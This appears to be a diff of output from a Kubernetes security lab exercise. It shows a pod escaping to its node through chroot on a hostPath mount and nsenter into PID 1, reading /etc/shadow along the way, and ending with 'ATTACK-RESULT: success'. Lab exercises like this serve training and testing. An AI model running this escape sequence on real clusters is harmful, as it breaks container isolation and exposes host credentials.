@@ -2,10 +2,10 @@
 + kubectl -n lab exec debug-tools -- sh -c hostname; ps | head -5
 debug-tools
 PID   USER     TIME  COMMAND
-    1 root      0:00 {systemd} /sbin/init
-   86 root      0:00 /usr/lib/systemd/systemd-journald
-  127 root      0:05 /usr/local/bin/containerd
-  292 root      0:00 /usr/local/bin/containerd-shim-runc-v2 -namespace k8s.io -id 821fc5613acd3c745e7b0785c6351dcc0aee2ce562991c136e15a73e1dd8b259 -address /run/containerd/containerd.sock
+    1 root      0:01 {systemd} /sbin/init
+   87 root      0:00 /usr/lib/systemd/systemd-journald
+  127 root      0:11 /usr/local/bin/containerd
+  296 root      0:00 /usr/local/bin/containerd-shim-runc-v2 -namespace k8s.io -id 2ad8068034fae6c71cb4f7353fb0771c4de06325e4b7fa295bafcddbf78100f4 -address /run/containerd/containerd.sock
 == 2. Входим в корень ноды через chroot на смонтированный hostPath
 + kubectl -n lab exec debug-tools -- chroot /host sh -c hostname; cat /etc/shadow | head -3
 debug-tools
@@ -18,3 +18,4 @@ bin:*:20668:0:99999:7:::
 + kubectl -n lab exec debug-tools -- nsenter -t 1 -m -u -i -n -p -- sh -c hostname; ls /tmp/lab01-pwned
 k8s-sec-lab-control-plane
 /tmp/lab01-pwned
+ATTACK-RESULT: success
